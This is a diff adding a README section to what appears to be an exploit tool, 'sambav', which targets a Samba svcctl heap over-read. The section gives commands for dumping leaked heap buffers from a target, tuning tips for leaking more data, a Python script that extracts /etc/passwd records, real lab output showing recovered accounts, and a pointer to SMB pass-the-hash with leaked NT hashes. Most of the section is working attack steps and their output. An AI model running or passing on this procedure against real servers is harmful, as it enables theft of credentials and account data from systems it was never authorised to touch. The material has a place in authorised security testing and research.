@@ -403,6 +403,66 @@ pdbedit -L -w
 | `scan --hashes-out` is empty | Normal on a quiet host — `scan` is unprimed; use `steal`/`dump` for hash extraction |
 | Target unreachable from Windows | Publish Docker SMB port (`-p 127.0.0.1:1445:445`) and scan `127.0.0.1:1445` |
 
+### 6. Leak other heap-resident fragments (`/etc/passwd`, usernames, paths)
+
+The svcctl bug is an over-read of `rpcd_classic`'s heap, so it does not only expose passdb records. Anything already resident in that same worker's heap can appear in leaked buffers - for example `/etc/passwd` entries loaded by NSS during account lookups, usernames, home directories, shell paths, SIDs, service/registry strings, and TDB paths.
+
+`dump`, `steal`, and `leak` only print extracted NT hashes automatically. To see the raw data, save the leaked buffers with `-o FILE` (the file contains every 8192-byte reply concatenated):
+
+```bash
+./sambav dump 10.0.0.10 --prime sambauser,otheruser -n 60 --conns 5 -o leak.bin
+```
+
+Then scan `leak.bin` for passwd-style records. This lab-verified extractor uses only the Python standard library:
+
+```bash
+python3 - leak.bin <<'EOF'
+import re, sys
+
+data = open(sys.argv[1], "rb").read()
+shells = {"sh", "bash", "dash", "zsh", "ash", "false", "nologin", "halt", "sync"}
+seen = []
+for m in re.finditer(rb"[ -~]{8,}", data):
+    s = m.group().decode("ascii")
+    p = s.split(":")
+    if (len(p) == 7 and p[0][:1].isalpha()
+            and all(c.isalnum() or c in "_-" for c in p[0])
+            and p[2].isdigit() and p[3].isdigit()
+            and p[5].startswith("/") and p[6].startswith("/")
+            and p[6].rsplit("/", 1)[-1] in shells):
+        if s not in seen:
+            seen.append(s)
+print(*seen, sep="\n")
+EOF
+```
+
+Real output from the lab (`samba-vuln`, 60 rounds, 5 connections):
+
+```text
+sambauser:x:1000:1000::/invalid:/bin/false
+otheruser:x:1001:1001::/invalid:/bin/false
+goverify:x:1002:1002::/home/goverify:/bin/false
+halt:x:7:0:halt:/sbin:/sbin/halt
+mail:x:8:12:mail:/var/spool/mail:/usr/sbin/nologin
+ftp:x:14:50:FTP User:/var/ftp:/usr/sbin/nologin
+...
+```
+
+This happens because Samba resolves accounts through NSS (`getpwnam`/`getpwuid`) while authenticating in `rpcd_classic`; the local user database read from `/etc/passwd` stays in freed heap buffers, which the oversized `RQueryServiceStatusEx` reply then returns.
+
+Tips for recovering more fragments:
+
+- Prime known accounts (`--prime sambauser,otheruser` or `--prime-file users.txt`) and use `--conns 5` with `-n 60` or more (or `-n 0` until Ctrl-C). More fresh connections reclaim more heap chunks.
+- Keep `--offered 8192` (default); a larger reply exposes more heap bytes per call.
+- Records may be truncated, split across allocations, or interleaved with binary data. The extractor above filters to clean, complete entries; repeated runs or higher `-n` can recover more.
+- Entries for accounts you did not prime can still appear because NSS loads `/etc/passwd` as a whole (for example `halt`, `mail`, `ftp`, `nobody`, `systemd-oom`, `unbound`).
+
+Limitations:
+
+- This is residual-memory disclosure, not arbitrary file read. Only data that `rpcd_classic` already had in its heap (for example files read by NSS, passdb records, TDB/registry strings) can leak; files never loaded by that process will not appear.
+- `/etc/passwd` leaks because NSS reads it during user lookups; it does not mean `/etc/shadow` or arbitrary paths can be requested. Treat recovered entries as partial fragments, not a guaranteed full copy.
+- For files on SMB shares, a leaked NT hash can be used for SMB pass-the-hash as the victim account (if that account has read access to the share). 
+
 ---
 
 ## How it works
